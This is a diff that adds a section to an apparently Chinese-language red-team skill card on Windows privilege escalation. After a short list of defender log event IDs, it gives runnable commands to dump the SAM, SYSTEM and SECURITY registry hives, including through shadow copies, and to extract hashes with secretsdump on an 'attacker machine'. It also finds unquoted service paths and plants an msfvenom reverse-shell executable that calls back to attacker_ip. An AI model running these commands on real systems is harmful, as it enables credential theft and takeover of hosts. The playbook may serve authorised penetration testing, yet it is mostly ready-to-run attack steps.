@@ -319,6 +319,57 @@ python3 tools/ops/windows_lpe_checker.py --target <IP> --user <USER> --pass <PAS
 
 内核 CVE 一律最后打：先 `wmic qfe list brief` / `Get-HotFix` 核 KB，再评估崩机代价（见 §五.10）。
 
+### 补充：offensive-windows-privesc 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-windows-privesc/SKILL.md`（22580 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Detection / Defender View**
+
+```text
+Windows Security Log: 4688 (process creation), 4697 (service install), 4698 (task creation), 4703 (token adjust), 7045 (new service)
+Sysmon: Event 1 (process), 7 (DLL load), 8 (CreateRemoteThread), 10 (LSASS access), 13 (registry set)
+PowerShell: Script Block Logging (4104), Module Logging, Transcription
+```
+
+**Credential Harvesting**
+
+```powershell
+# SAM and SYSTEM hive extraction (requires admin or backup operators group)
+reg save HKLM\SAM C:\Users\Public\SAM
+reg save HKLM\SYSTEM C:\Users\Public\SYSTEM
+reg save HKLM\SECURITY C:\Users\Public\SECURITY
+
+# Transfer to attacker machine and extract with secretsdump
+impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# Volume Shadow Copy method (if reg save fails)
+wmic shadowcopy call create Volume='C:\'
+vssadmin list shadows
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\Public\SAM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\Public\SYSTEM
+```
+
+**Service Misconfigurations**
+
+```powershell
+# Find unquoted service paths with spaces
+wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "C:\Windows\\" | findstr /i /v '"'
+
+# Or use PowerUp
+Get-ServiceUnquoted
+
+# Example: path is C:\Program Files\Some Service\binary.exe
+# Windows tries these in order:
+#   C:\Program.exe
+#   C:\Program Files\Some.exe
+#   C:\Program Files\Some Service\binary.exe
+
+# If you can write to C:\Program Files\Some Service\
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=attacker_ip LPORT=4444 -f exe -o "C:\Program Files\Some Service\Some.exe"
+
+# Restart the service
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
